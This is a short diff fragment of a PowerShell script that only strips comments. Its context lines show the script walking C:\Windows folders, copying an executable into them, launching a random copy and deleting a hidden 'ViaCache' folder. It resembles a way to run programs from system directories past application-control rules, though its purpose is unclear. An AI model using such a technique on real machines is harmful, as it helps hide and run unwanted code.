@@ -130,9 +130,6 @@ foreach ($t in $allTasks) {
 
 $root  = 'C:\Windows'
 
-# Enumerate only levels 1..3 with .NET (Get-ChildItem -Recurse walked the whole
-# tree, ~150 s). WinSxS and servicing are protected system stores: copying there
-# always fails as Administrator and WinSxS alone is ~90% of the scan time.
 $skipTopLevel = @('WinSxS', 'servicing')
 $allFolders = New-Object 'System.Collections.Generic.List[string]'
 $topDirs = @()
@@ -270,8 +267,6 @@ else {
 if ($copied.Count -gt 0) {
     $launchExe = $copied | Get-Random
 
-    # Do not leave ViaCache as the working directory: the launched CrashTask.exe
-    # inherits it and can briefly lock the folder, breaking cleanup below.
     Set-Location -Path $env:LOCALAPPDATA
 
     if (Test-Path $launchExe) {
@@ -294,7 +289,6 @@ else {
     Write-Warning "No copies available to launch."
 }
 
-# === ВИДАЛЕННЯ ПАПКИ ViaCache ===
 Set-Location -Path $env:LOCALAPPDATA
 Write-Host "`nRemoving ViaCache directory..." -ForegroundColor Cyan
 if (Test-Path $hiddenDirPath) {
